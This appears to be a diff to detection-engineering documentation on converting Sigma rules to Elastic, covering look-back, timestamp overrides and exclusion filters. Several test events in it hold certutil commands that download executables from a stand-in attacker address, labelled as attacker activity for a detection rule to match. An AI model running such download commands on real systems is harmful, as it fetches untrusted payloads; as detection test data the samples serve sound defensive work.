@@ -49,8 +49,8 @@ detection:
 ```
 ```json events
 [
-  {"_expect": true, "_note": "lowercase", "Image": "C:\\Windows\\System32\\certutil.exe", "CommandLine": "certutil -urlcache -f http://203.0.113.5/a.exe a.exe"},
-  {"_expect": true, "_note": "uppercase", "Image": "C:\\WINDOWS\\SYSTEM32\\CERTUTIL.EXE", "CommandLine": "CERTUTIL -URLCACHE -F http://203.0.113.5/a.exe a.exe"}
+  {"_expect": true, "_note": "An attacker downloads a payload with certutil typed in lowercase", "Image": "C:\\Windows\\System32\\certutil.exe", "CommandLine": "certutil -urlcache -f http://203.0.113.5/a.exe a.exe"},
+  {"_expect": true, "_note": "An attacker downloads a payload with certutil typed in uppercase", "Image": "C:\\WINDOWS\\SYSTEM32\\CERTUTIL.EXE", "CommandLine": "CERTUTIL -URLCACHE -F http://203.0.113.5/a.exe a.exe"}
 ]
 ```
 
@@ -68,7 +68,7 @@ The fourth target adds the `ecs_windows_elastic_defend` [pipeline](/docs/pipelin
 
 Every Elastic rule has two schedule settings. **Runs every** sets how often the rule runs, and **Additional look-back time** extends each search backwards past the previous run. A rule that runs every 5 minutes with 1 minute of look-back searches the last 6 minutes on each run. Elastic's [rule settings page](https://github.com/elastic/docs-content/blob/main/solutions/security/detect-and-alert/common-rule-settings.md) recommends at least 1 minute so that a run that starts late does not skip events, and it explains that the overlap does not produce duplicate alerts.
 
-Look-back covers two different problems, and it handles only one of them well. A rule that starts late, for example while Kibana restarts, needs look-back equal to the delay. An event that reaches Elasticsearch late is harder. If an agent was offline for 20 minutes, its events arrive with a `@timestamp` that every run has already searched past, and no reasonable look-back reaches them. The fix for [late events](/docs/splunk/late-events) is a **timestamp override** on `event.ingested`, which makes the rule search by arrival time instead.
+Look-back covers two different problems, and it handles only one of them well. A rule that starts late, for example while Kibana restarts, needs look-back equal to the delay. An event that reaches Elasticsearch late is harder. If an agent was offline for 20 minutes, its events arrive with a `@timestamp` that every run has already searched past, and no reasonable look-back reaches them. The fix for [late events](/docs/splunk#late-events) is a **timestamp override** on `event.ingested`, which makes the rule search by arrival time instead.
 
 | Situation | What goes wrong | Fix |
 |---|---|---|
@@ -97,7 +97,7 @@ The cap matters most when something goes wrong at scale. A rule that fires on th
 
 ## Exceptions or Sigma filters
 
-Elastic and Sigma each have their own way to exclude known-good activity. Elastic [exceptions](https://github.com/elastic/docs-content/blob/main/solutions/security/detect-and-alert/add-manage-exceptions.md) are stored in Kibana and attached to a rule or to a shared exception list. Sigma [filters](/docs/pipelines/filters) are files in your repository that are merged into the query at conversion time. Both stop the alert from being created, and they differ in where the exclusion lives and how it matches.
+Elastic and Sigma each have their own way to exclude known-good activity. Elastic [exceptions](https://github.com/elastic/docs-content/blob/main/solutions/security/detect-and-alert/add-manage-exceptions.md) are stored in Kibana and attached to a rule or to a shared exception list. Sigma [filters](/docs/pipelines#filters-for-exclusions) are files in your repository that are merged into the query at conversion time. Both stop the alert from being created, and they differ in where the exclusion lives and how it matches.
 
 | | Elastic exception | Sigma filter |
 |---|---|---|
@@ -132,9 +132,9 @@ level: high
 ```
 ```json events
 [
-  {"_expect": true, "_note": "attacker shell", "Image": "C:\\Windows\\System32\\certutil.exe", "OriginalFileName": "CertUtil.exe", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "User": "CONTOSO\\jsmith", "CommandLine": "certutil -urlcache -f http://203.0.113.5/a.exe a.exe"},
-  {"_expect": false, "_note": "deploy agent", "Image": "C:\\Windows\\System32\\certutil.exe", "OriginalFileName": "CertUtil.exe", "ParentImage": "C:\\Program Files\\Contoso\\Deploy\\deploy-agent.exe", "User": "NT AUTHORITY\\SYSTEM", "CommandLine": "certutil -urlcache -f http://deploy.contoso.com/pkg.msi pkg.msi"},
-  {"_expect": true, "_note": "copied agent name", "Image": "C:\\Windows\\System32\\certutil.exe", "OriginalFileName": "CertUtil.exe", "ParentImage": "C:\\Users\\Public\\deploy-agent.exe", "User": "CONTOSO\\jsmith", "CommandLine": "certutil -urlcache -f http://203.0.113.5/b.exe b.exe"}
+  {"_expect": true, "_note": "An attacker in jsmith's cmd shell downloads a payload with certutil", "Image": "C:\\Windows\\System32\\certutil.exe", "OriginalFileName": "CertUtil.exe", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "User": "CONTOSO\\jsmith", "CommandLine": "certutil -urlcache -f http://203.0.113.5/a.exe a.exe"},
+  {"_expect": false, "_note": "The deploy agent runs certutil as SYSTEM to fetch an internal package", "Image": "C:\\Windows\\System32\\certutil.exe", "OriginalFileName": "CertUtil.exe", "ParentImage": "C:\\Program Files\\Contoso\\Deploy\\deploy-agent.exe", "User": "NT AUTHORITY\\SYSTEM", "CommandLine": "certutil -urlcache -f http://deploy.contoso.com/pkg.msi pkg.msi"},
+  {"_expect": true, "_note": "An attacker runs certutil from a fake deploy-agent.exe in the Public folder", "Image": "C:\\Windows\\System32\\certutil.exe", "OriginalFileName": "CertUtil.exe", "ParentImage": "C:\\Users\\Public\\deploy-agent.exe", "User": "CONTOSO\\jsmith", "CommandLine": "certutil -urlcache -f http://203.0.113.5/b.exe b.exe"}
 ]
 ```
 ```yaml filter focus="8"
@@ -169,9 +169,9 @@ level: high
 ```
 ```json events
 [
-  {"_expect": true, "_note": "attacker shell", "Image": "C:\\Windows\\System32\\certutil.exe", "OriginalFileName": "CertUtil.exe", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "User": "CONTOSO\\jsmith", "CommandLine": "certutil -urlcache -f http://203.0.113.5/a.exe a.exe"},
-  {"_expect": false, "_note": "deploy agent", "Image": "C:\\Windows\\System32\\certutil.exe", "OriginalFileName": "CertUtil.exe", "ParentImage": "C:\\Program Files\\Contoso\\Deploy\\deploy-agent.exe", "User": "NT AUTHORITY\\SYSTEM", "CommandLine": "certutil -urlcache -f http://deploy.contoso.com/pkg.msi pkg.msi"},
-  {"_expect": true, "_note": "copied agent name", "Image": "C:\\Windows\\System32\\certutil.exe", "OriginalFileName": "CertUtil.exe", "ParentImage": "C:\\Users\\Public\\deploy-agent.exe", "User": "CONTOSO\\jsmith", "CommandLine": "certutil -urlcache -f http://203.0.113.5/b.exe b.exe"}
+  {"_expect": true, "_note": "An attacker in jsmith's cmd shell downloads a payload with certutil", "Image": "C:\\Windows\\System32\\certutil.exe", "OriginalFileName": "CertUtil.exe", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "User": "CONTOSO\\jsmith", "CommandLine": "certutil -urlcache -f http://203.0.113.5/a.exe a.exe"},
+  {"_expect": false, "_note": "The deploy agent runs certutil as SYSTEM to fetch an internal package", "Image": "C:\\Windows\\System32\\certutil.exe", "OriginalFileName": "CertUtil.exe", "ParentImage": "C:\\Program Files\\Contoso\\Deploy\\deploy-agent.exe", "User": "NT AUTHORITY\\SYSTEM", "CommandLine": "certutil -urlcache -f http://deploy.contoso.com/pkg.msi pkg.msi"},
+  {"_expect": true, "_note": "An attacker runs certutil from a fake deploy-agent.exe in the Public folder", "Image": "C:\\Windows\\System32\\certutil.exe", "OriginalFileName": "CertUtil.exe", "ParentImage": "C:\\Users\\Public\\deploy-agent.exe", "User": "CONTOSO\\jsmith", "CommandLine": "certutil -urlcache -f http://203.0.113.5/b.exe b.exe"}
 ]
 ```
 ```yaml filter focus="8-10"
